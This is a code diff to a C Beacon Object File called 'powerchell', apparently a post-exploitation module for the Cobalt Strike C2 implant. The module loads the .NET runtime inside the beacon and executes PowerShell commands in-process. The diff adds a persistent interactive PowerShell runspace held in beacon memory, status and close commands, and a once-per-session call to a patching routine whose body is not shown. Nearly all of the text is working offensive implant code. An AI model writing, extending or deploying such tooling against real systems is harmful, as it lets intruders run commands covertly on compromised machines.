@@ -5,6 +5,12 @@
 
 #define HEAP_ZERO_MEMORY 0x00000008
 #define CP_UTF8 65001
+#define POWERCHELL_CTX_KEY "powerchell_ctx"
+#define POWERCHELL_CTX_MAGIC 0x50433548
+
+DECLSPEC_IMPORT BOOL BeaconAddValue(const char* key, void* ptr);
+DECLSPEC_IMPORT void* BeaconGetValue(const char* key);
+DECLSPEC_IMPORT BOOL BeaconRemoveValue(const char* key);
 
 typedef struct _CLR_CONTEXT {
     ICLRMetaHost* pMetaHost;
@@ -13,6 +19,13 @@ typedef struct _CLR_CONTEXT {
     IUnknown* pAppDomainThunk;
     AppDomain* pAppDomain;
 } CLR_CONTEXT;
+
+typedef struct _PERSISTENT_CTX {
+    CLR_CONTEXT clr;
+    VARIANT vtPowerShell;
+    DWORD magic;
+    BOOL patched;
+} PERSISTENT_CTX;
 
 static void CtxInit(CLR_CONTEXT* c)
 {
@@ -551,34 +564,145 @@ static void PatchAllTheThings(AppDomain* pAppDomain)
 // PowerShell hosting
 // ---------------------------
 
-static BOOL RunPowerShellCommand(AppDomain* ad, LPCWSTR cmd, char** pOutUtf8)
+static BOOL Utf8ToWide(const char* in, wchar_t** pOut)
 {
-    BOOL ok = FALSE;
-    Assembly* aSMA = NULL;
-    Type* tPowerShell = NULL;
-    VARIANT vtEmpty;
-    VARIANT vtPs;
-    VARIANT vtRes;
+    if (!in || !pOut)
+        return FALSE;
 
-    VariantInitEmpty(&vtEmpty);
-    VariantInitEmpty(&vtPs);
-    VariantInitEmpty(&vtRes);
+    *pOut = NULL;
 
-    if (!AppDomainLoadAssemblyByName(ad, L"System.Management.Automation", &aSMA))
-        goto cleanup;
+    size_t wlen = 0;
+    size_t need = 0;
+    MSVCRT$mbstowcs_s(&wlen, NULL, 0, in, 0);
+    need = wlen + 1;
 
-    if (!AssemblyGetType(aSMA, L"System.Management.Automation.PowerShell", &tPowerShell))
-        goto cleanup;
+    wchar_t* out = (wchar_t*)MSVCRT$malloc(sizeof(wchar_t) * need);
+    if (!out)
+        return FALSE;
 
-    // PowerShell.Create()
+    MSVCRT$memset(out, 0, sizeof(wchar_t) * need);
+    if (MSVCRT$mbstowcs_s(&wlen, out, need, in, (size_t)-1) != 0)
     {
-        VARIANT vtTarget;
-        VariantInitEmpty(&vtTarget);
-
-        if (!InvokeMember(tPowerShell, L"Create", (BindingFlags)(BindingFlags_Public | BindingFlags_Static | BindingFlags_InvokeMethod), vtTarget, NULL, &vtPs))
-            goto cleanup;
+        MSVCRT$free(out);
+        return FALSE;
     }
 
+    *pOut = out;
+    return TRUE;
+}
+
+static BOOL CaptureInvokeOutput(AppDomain* ad, VARIANT vtRes, char** pOutUtf8)
+{
+    BOOL ok = FALSE;
+    Assembly* aMscorlib = NULL;
+    Type* tObject = NULL;
+    char* acc = NULL;
+    VARIANT vtResType;
+    VARIANT vtCount;
+
+    VariantInitEmpty(&vtResType);
+    VariantInitEmpty(&vtCount);
+
+    *pOutUtf8 = NULL;
+
+    if (!AppDomainLoadAssemblyByName(ad, L"mscorlib", &aMscorlib))
+        goto cleanup;
+
+    if (!AssemblyGetType(aMscorlib, L"System.Object", &tObject))
+        goto cleanup;
+
+    // runtime type of result
+    if (!InvokeMember(tObject, L"GetType", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtRes, NULL, &vtResType))
+        goto cleanup;
+
+    Type* tResRuntime = NULL;
+    if (vtResType.vt == VT_DISPATCH)
+        tResRuntime = (Type*)vtResType.pdispVal;
+    else if (vtResType.vt == VT_UNKNOWN)
+        tResRuntime = (Type*)vtResType.punkVal;
+
+    if (!tResRuntime)
+        goto cleanup;
+
+    if (!InvokeMember(tResRuntime, L"Count", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_GetProperty), vtRes, NULL, &vtCount))
+        goto cleanup;
+
+    LONG count = 0;
+    if (vtCount.vt == VT_I4)
+        count = vtCount.lVal;
+    else if (vtCount.vt == VT_I2)
+        count = vtCount.iVal;
+
+    SIZE_T cap = 0, len = 0;
+
+    for (LONG i = 0; i < count; i++)
+    {
+        VARIANT vIdx;
+        VariantFromI4(&vIdx, i);
+        SAFEARRAY* idxArgs = MakeVariantArgs(&vIdx, 1);
+        if (!idxArgs)
+            break;
+
+        VARIANT vtItem;
+        VariantInitEmpty(&vtItem);
+
+        if (InvokeMember(tResRuntime, L"Item", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_GetProperty), vtRes, idxArgs, &vtItem))
+        {
+            VARIANT vtItemType;
+            VariantInitEmpty(&vtItemType);
+
+            if (InvokeMember(tObject, L"GetType", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtItem, NULL, &vtItemType))
+            {
+                Type* tItemRuntime = NULL;
+                if (vtItemType.vt == VT_DISPATCH)
+                    tItemRuntime = (Type*)vtItemType.pdispVal;
+                else if (vtItemType.vt == VT_UNKNOWN)
+                    tItemRuntime = (Type*)vtItemType.punkVal;
+
+                if (tItemRuntime)
+                {
+                    VARIANT vtStr;
+                    VariantInitEmpty(&vtStr);
+
+                    if (InvokeMember(tItemRuntime, L"ToString", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtItem, NULL, &vtStr))
+                    {
+                        if (vtStr.vt == VT_BSTR)
+                        {
+                            char* s = Utf8FromBstr(vtStr.bstrVal);
+                            if (s)
+                            {
+                                AppendStr(&acc, &cap, &len, s);
+                                KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, s);
+                            }
+                        }
+                        OLEAUT32$VariantClear(&vtStr);
+                    }
+                }
+
+                OLEAUT32$VariantClear(&vtItemType);
+            }
+
+            OLEAUT32$VariantClear(&vtItem);
+        }
+
+        OLEAUT32$SafeArrayDestroy(idxArgs);
+    }
+
+    *pOutUtf8 = acc;
+    ok = TRUE;
+
+cleanup:
+    if (!ok && acc)
+        KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, acc);
+    if (tObject) tObject->lpVtbl->Release((IType*)tObject);
+    if (aMscorlib) aMscorlib->lpVtbl->Release((IAssembly*)aMscorlib);
+    OLEAUT32$VariantClear(&vtResType);
+    OLEAUT32$VariantClear(&vtCount);
+    return ok;
+}
+
+static BOOL BuildPowerShellPipeline(Type* tPowerShell, VARIANT vtPs, LPCWSTR cmd)
+{
     // AddScript(cmd)
     {
         BSTR bCmd = OLEAUT32$SysAllocString(cmd);
@@ -587,17 +711,20 @@ static BOOL RunPowerShellCommand(AppDomain* ad, LPCWSTR cmd, char** pOutUtf8)
 
         SAFEARRAY* args = MakeVariantArgs(&vCmd, 1);
         if (!args)
-            goto cleanup;
+            return FALSE;
 
         VARIANT vtTmp;
         VariantInitEmpty(&vtTmp);
 
         if (!InvokeMember(tPowerShell, L"AddScript", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtPs, args, &vtTmp))
         {
+            OLEAUT32$VariantClear(&vtTmp);
+            OLEAUT32$VariantClear(&vCmd);
             OLEAUT32$SafeArrayDestroy(args);
-            goto cleanup;
+            return FALSE;
         }
 
+        OLEAUT32$VariantClear(&vCmd);
         OLEAUT32$SafeArrayDestroy(args);
         OLEAUT32$VariantClear(&vtTmp);
     }
@@ -617,145 +744,246 @@ static BOOL RunPowerShellCommand(AppDomain* ad, LPCWSTR cmd, char** pOutUtf8)
 
         SAFEARRAY* args = MakeVariantArgs(argsV, 2);
         if (!args)
-            goto cleanup;
+            return FALSE;
 
         VARIANT vtTmp;
         VariantInitEmpty(&vtTmp);
 
         if (!InvokeMember(tPowerShell, L"AddCommand", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtPs, args, &vtTmp))
         {
+            OLEAUT32$VariantClear(&vtTmp);
+            OLEAUT32$VariantClear(&vCommand);
             OLEAUT32$SafeArrayDestroy(args);
-            goto cleanup;
+            return FALSE;
         }
 
+        OLEAUT32$VariantClear(&vCommand);
         OLEAUT32$SafeArrayDestroy(args);
         OLEAUT32$VariantClear(&vtTmp);
     }
 
-    // Apply patches (stubs for now)
-    PatchAllTheThings(ad);
+    return TRUE;
+}
+
+static BOOL ClearPowerShellCommands(AppDomain* ad, Type* tPowerShell, VARIANT vtPs)
+{
+    BOOL ok = FALSE;
+    Assembly* aMscorlib = NULL;
+    Type* tObject = NULL;
+    VARIANT vtCommands;
+    VARIANT vtCommandsType;
+    VARIANT vtTmp;
+
+    VariantInitEmpty(&vtCommands);
+    VariantInitEmpty(&vtCommandsType);
+    VariantInitEmpty(&vtTmp);
+
+    if (!InvokeMember(tPowerShell, L"Commands", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_GetProperty), vtPs, NULL, &vtCommands))
+        goto cleanup;
+
+    if (!AppDomainLoadAssemblyByName(ad, L"mscorlib", &aMscorlib))
+        goto cleanup;
+
+    if (!AssemblyGetType(aMscorlib, L"System.Object", &tObject))
+        goto cleanup;
+
+    if (!InvokeMember(tObject, L"GetType", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtCommands, NULL, &vtCommandsType))
+        goto cleanup;
+
+    Type* tCommandsRuntime = NULL;
+    if (vtCommandsType.vt == VT_DISPATCH)
+        tCommandsRuntime = (Type*)vtCommandsType.pdispVal;
+    else if (vtCommandsType.vt == VT_UNKNOWN)
+        tCommandsRuntime = (Type*)vtCommandsType.punkVal;
+
+    if (!tCommandsRuntime)
+        goto cleanup;
+
+    ok = InvokeMember(tCommandsRuntime, L"Clear", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtCommands, NULL, &vtTmp);
+
+cleanup:
+    if (tObject) tObject->lpVtbl->Release((IType*)tObject);
+    if (aMscorlib) aMscorlib->lpVtbl->Release((IAssembly*)aMscorlib);
+    OLEAUT32$VariantClear(&vtTmp);
+    OLEAUT32$VariantClear(&vtCommandsType);
+    OLEAUT32$VariantClear(&vtCommands);
+    return ok;
+}
+
+static BOOL ExecuteWithPowerShellInstance(AppDomain* ad, VARIANT vtPs, LPCWSTR cmd, char** pOutUtf8)
+{
+    BOOL ok = FALSE;
+    Assembly* aSMA = NULL;
+    Type* tPowerShell = NULL;
+    VARIANT vtRes;
+    VariantInitEmpty(&vtRes);
+
+    if (!AppDomainLoadAssemblyByName(ad, L"System.Management.Automation", &aSMA))
+        goto cleanup;
+
+    if (!AssemblyGetType(aSMA, L"System.Management.Automation.PowerShell", &tPowerShell))
+        goto cleanup;
+
+    if (!ClearPowerShellCommands(ad, tPowerShell, vtPs))
+        goto cleanup;
+
+    if (!BuildPowerShellPipeline(tPowerShell, vtPs, cmd))
+        goto cleanup;
 
     // Invoke()
     if (!InvokeMember(tPowerShell, L"Invoke", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtPs, NULL, &vtRes))
         goto cleanup;
 
-    // Capture output
-    // Strategy:
-    //  1) Use mscorlib System.Object.GetType() to get the runtime type of vtRes
-    //  2) Use that runtime type to read Count + Item[i]
-    //  3) For each item, call GetType() + ToString() and concatenate
-    {
-        Assembly* aMscorlib = NULL;
-        Type* tObject = NULL;
-        VARIANT vtResType;
-        VARIANT vtCount;
-        VariantInitEmpty(&vtResType);
-        VariantInitEmpty(&vtCount);
-
-        if (!AppDomainLoadAssemblyByName(ad, L"mscorlib", &aMscorlib))
-            goto done_capture;
-
-        if (!AssemblyGetType(aMscorlib, L"System.Object", &tObject))
-            goto done_capture;
-
-        // runtime type of result
-        if (!InvokeMember(tObject, L"GetType", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtRes, NULL, &vtResType))
-            goto done_capture;
-
-        Type* tResRuntime = NULL;
-        if (vtResType.vt == VT_DISPATCH)
-            tResRuntime = (Type*)vtResType.pdispVal;
-        else if (vtResType.vt == VT_UNKNOWN)
-            tResRuntime = (Type*)vtResType.punkVal;
-
-        if (!tResRuntime)
-            goto done_capture;
-
-        if (!InvokeMember(tResRuntime, L"Count", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_GetProperty), vtRes, NULL, &vtCount))
-            goto done_capture;
-
-        LONG count = 0;
-        if (vtCount.vt == VT_I4)
-            count = vtCount.lVal;
-        else if (vtCount.vt == VT_I2)
-            count = vtCount.iVal;
-
-        char* acc = NULL;
-        SIZE_T cap = 0, len = 0;
-
-        for (LONG i = 0; i < count; i++)
-        {
-            VARIANT vIdx;
-            VariantFromI4(&vIdx, i);
-            SAFEARRAY* idxArgs = MakeVariantArgs(&vIdx, 1);
-            if (!idxArgs)
-                break;
-
-            VARIANT vtItem;
-            VariantInitEmpty(&vtItem);
-
-            if (InvokeMember(tResRuntime, L"Item", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_GetProperty), vtRes, idxArgs, &vtItem))
-            {
-                // item.GetType()
-                VARIANT vtItemType;
-                VariantInitEmpty(&vtItemType);
-
-                if (InvokeMember(tObject, L"GetType", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtItem, NULL, &vtItemType))
-                {
-                    Type* tItemRuntime = NULL;
-                    if (vtItemType.vt == VT_DISPATCH)
-                        tItemRuntime = (Type*)vtItemType.pdispVal;
-                    else if (vtItemType.vt == VT_UNKNOWN)
-                        tItemRuntime = (Type*)vtItemType.punkVal;
-
-                    if (tItemRuntime)
-                    {
-                        VARIANT vtStr;
-                        VariantInitEmpty(&vtStr);
-
-                        if (InvokeMember(tItemRuntime, L"ToString", (BindingFlags)(BindingFlags_Public | BindingFlags_Instance | BindingFlags_InvokeMethod), vtItem, NULL, &vtStr))
-                        {
-                            if (vtStr.vt == VT_BSTR)
-                            {
-                                char* s = Utf8FromBstr(vtStr.bstrVal);
-                                if (s)
-                                {
-                                    AppendStr(&acc, &cap, &len, s);
-                                    KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, s);
-                                }
-                            }
-                            OLEAUT32$VariantClear(&vtStr);
-                        }
-                    }
-
-                    OLEAUT32$VariantClear(&vtItemType);
-                }
-
-                OLEAUT32$VariantClear(&vtItem);
-            }
-
-            OLEAUT32$SafeArrayDestroy(idxArgs);
-        }
-
-        *pOutUtf8 = acc;
-        ok = TRUE;
-
-    done_capture:
-        if (tObject) tObject->lpVtbl->Release((IType*)tObject);
-        if (aMscorlib) aMscorlib->lpVtbl->Release((IAssembly*)aMscorlib);
-        OLEAUT32$VariantClear(&vtResType);
-        // vtCount cleared if initialized
-        OLEAUT32$VariantClear(&vtCount);
-    }
+    ok = CaptureInvokeOutput(ad, vtRes, pOutUtf8);
 
 cleanup:
     if (tPowerShell) tPowerShell->lpVtbl->Release((IType*)tPowerShell);
     if (aSMA) aSMA->lpVtbl->Release((IAssembly*)aSMA);
-
     OLEAUT32$VariantClear(&vtRes);
-    OLEAUT32$VariantClear(&vtPs);
-
     return ok;
+}
+
+static BOOL CreatePowerShellInstance(AppDomain* ad, VARIANT* pOutPs)
+{
+    BOOL ok = FALSE;
+    Assembly* aSMA = NULL;
+    Type* tPowerShell = NULL;
+    VARIANT vtTarget;
+
+    VariantInitEmpty(&vtTarget);
+    VariantInitEmpty(pOutPs);
+
+    if (!AppDomainLoadAssemblyByName(ad, L"System.Management.Automation", &aSMA))
+        goto cleanup;
+
+    if (!AssemblyGetType(aSMA, L"System.Management.Automation.PowerShell", &tPowerShell))
+        goto cleanup;
+
+    ok = InvokeMember(tPowerShell, L"Create", (BindingFlags)(BindingFlags_Public | BindingFlags_Static | BindingFlags_InvokeMethod), vtTarget, NULL, pOutPs);
+
+cleanup:
+    if (tPowerShell) tPowerShell->lpVtbl->Release((IType*)tPowerShell);
+    if (aSMA) aSMA->lpVtbl->Release((IAssembly*)aSMA);
+    return ok;
+}
+
+static BOOL RunPowerShellCommand(AppDomain* ad, LPCWSTR cmd, char** pOutUtf8)
+{
+    BOOL ok = FALSE;
+    VARIANT vtPs;
+    VariantInitEmpty(&vtPs);
+
+    if (!CreatePowerShellInstance(ad, &vtPs))
+        return FALSE;
+
+    // Keep one-shot behavior unchanged: patches on each invocation.
+    PatchAllTheThings(ad);
+
+    ok = ExecuteWithPowerShellInstance(ad, vtPs, cmd, pOutUtf8);
+    OLEAUT32$VariantClear(&vtPs);
+    return ok;
+}
+
+static PERSISTENT_CTX* GetPersistentCtx(void)
+{
+    PERSISTENT_CTX* ctx = (PERSISTENT_CTX*)BeaconGetValue(POWERCHELL_CTX_KEY);
+    if (!ctx)
+        return NULL;
+
+    if (ctx->magic != POWERCHELL_CTX_MAGIC)
+    {
+        BeaconPrintf(CALLBACK_ERROR, "[powerchell] Persistent context sentinel mismatch; removing stale pointer");
+        BeaconRemoveValue(POWERCHELL_CTX_KEY);
+        return NULL;
+    }
+
+    return ctx;
+}
+
+static void FreePersistentCtx(PERSISTENT_CTX* ctx)
+{
+    if (!ctx)
+        return;
+
+    OLEAUT32$VariantClear(&ctx->vtPowerShell);
+    CtxCleanup(&ctx->clr);
+    ctx->magic = 0;
+    ctx->patched = FALSE;
+    KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, ctx);
+}
+
+static PERSISTENT_CTX* InitPersistentCtx(void)
+{
+    PERSISTENT_CTX* ctx = (PERSISTENT_CTX*)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, sizeof(PERSISTENT_CTX));
+    if (!ctx)
+        return NULL;
+
+    CtxInit(&ctx->clr);
+    VariantInitEmpty(&ctx->vtPowerShell);
+    ctx->magic = POWERCHELL_CTX_MAGIC;
+    ctx->patched = FALSE;
+
+    if (!ClrInit(&ctx->clr))
+    {
+        FreePersistentCtx(ctx);
+        return NULL;
+    }
+
+    if (!CreatePowerShellInstance(ctx->clr.pAppDomain, &ctx->vtPowerShell))
+    {
+        FreePersistentCtx(ctx);
+        return NULL;
+    }
+
+    if (!ctx->patched)
+    {
+        PatchAllTheThings(ctx->clr.pAppDomain);
+        ctx->patched = TRUE;
+    }
+
+    if (!BeaconAddValue(POWERCHELL_CTX_KEY, ctx))
+    {
+        FreePersistentCtx(ctx);
+        return NULL;
+    }
+
+    return ctx;
+}
+
+static BOOL InteractiveExecute(LPCWSTR cmd, char** pOutUtf8)
+{
+    PERSISTENT_CTX* ctx = GetPersistentCtx();
+    if (!ctx)
+    {
+        ctx = InitPersistentCtx();
+        if (!ctx)
+            return FALSE;
+    }
+
+    return ExecuteWithPowerShellInstance(ctx->clr.pAppDomain, ctx->vtPowerShell, cmd, pOutUtf8);
+}
+
+static void InteractiveStatus(void)
+{
+    PERSISTENT_CTX* ctx = GetPersistentCtx();
+    if (ctx)
+        BeaconPrintf(CALLBACK_OUTPUT, "[powerchell] interactive runspace: active");
+    else
+        BeaconPrintf(CALLBACK_OUTPUT, "[powerchell] interactive runspace: inactive");
+}
+
+static void InteractiveClose(void)
+{
+    PERSISTENT_CTX* ctx = GetPersistentCtx();
+    if (!ctx)
+    {
+        BeaconPrintf(CALLBACK_OUTPUT, "[powerchell] interactive runspace: none");
+        return;
+    }
+
+    BeaconRemoveValue(POWERCHELL_CTX_KEY);
+    FreePersistentCtx(ctx);
+    BeaconPrintf(CALLBACK_OUTPUT, "[powerchell] interactive runspace: closed");
 }
 
 void go(char* buffer, unsigned long length)
@@ -772,13 +1000,19 @@ void go(char* buffer, unsigned long length)
         return;
     }
 
-    if (MSVCRT$strcmp(mode, "-interactive") == 0)
+    if (MSVCRT$strcmp(mode, "-interactive-status") == 0)
     {
-        BeaconPrintf(CALLBACK_ERROR, "[powerchell] interactive mode not implemented yet");
+        InteractiveStatus();
         return;
     }
 
-    if (MSVCRT$strcmp(mode, "-c") != 0)
+    if (MSVCRT$strcmp(mode, "-interactive-close") == 0)
+    {
+        InteractiveClose();
+        return;
+    }
+
+    if (MSVCRT$strcmp(mode, "-interactive") != 0 && MSVCRT$strcmp(mode, "-c") != 0)
     {
         BeaconPrintf(CALLBACK_ERROR, "[powerchell] Unknown mode: %s", mode);
         return;
@@ -786,49 +1020,45 @@ void go(char* buffer, unsigned long length)
 
     if (!cmd || MSVCRT$strlen(cmd) == 0)
     {
-        BeaconPrintf(CALLBACK_ERROR, "[powerchell] -c requires a command string");
+        BeaconPrintf(CALLBACK_ERROR, "[powerchell] %s requires a command string", mode);
         return;
     }
 
-    // Convert command to wide
-    size_t wlen = 0;
-    size_t need = 0;
-    MSVCRT$mbstowcs_s(&wlen, NULL, 0, cmd, 0);
-    need = wlen + 1;
-
-    wchar_t* wcmd = (wchar_t*)MSVCRT$malloc(sizeof(wchar_t) * need);
-    if (!wcmd)
-    {
-        BeaconPrintf(CALLBACK_ERROR, "[powerchell] malloc failed");
-        return;
-    }
-    MSVCRT$memset(wcmd, 0, sizeof(wchar_t) * need);
-
-    if (MSVCRT$mbstowcs_s(&wlen, wcmd, need, cmd, (size_t)-1) != 0)
+    wchar_t* wcmd = NULL;
+    if (!Utf8ToWide(cmd, &wcmd))
     {
         BeaconPrintf(CALLBACK_ERROR, "[powerchell] failed to convert cmd to wide");
-        MSVCRT$free(wcmd);
-        return;
-    }
-
-    CLR_CONTEXT cc;
-    CtxInit(&cc);
-
-    if (!ClrInit(&cc))
-    {
-        BeaconPrintf(CALLBACK_ERROR, "[powerchell] CLR init failed");
-        MSVCRT$free(wcmd);
-        CtxCleanup(&cc);
         return;
     }
 
     char* out = NULL;
-    if (!RunPowerShellCommand(cc.pAppDomain, wcmd, &out))
+    BOOL ok = FALSE;
+
+    if (MSVCRT$strcmp(mode, "-interactive") == 0)
+    {
+        ok = InteractiveExecute(wcmd, &out);
+    }
+    else
+    {
+        CLR_CONTEXT cc;
+        CtxInit(&cc);
+
+        if (!ClrInit(&cc))
+        {
+            BeaconPrintf(CALLBACK_ERROR, "[powerchell] CLR init failed");
+            MSVCRT$free(wcmd);
+            return;
+        }
+
+        ok = RunPowerShellCommand(cc.pAppDomain, wcmd, &out);
+        CtxCleanup(&cc);
+    }
+
+    if (!ok)
     {
         BeaconPrintf(CALLBACK_ERROR, "[powerchell] PowerShell execution failed");
         MSVCRT$free(wcmd);
         if (out) KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, out);
-        CtxCleanup(&cc);
         return;
     }
 
@@ -843,5 +1073,4 @@ void go(char* buffer, unsigned long length)
 
     if (out) KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, out);
     MSVCRT$free(wcmd);
-    CtxCleanup(&cc);
 }
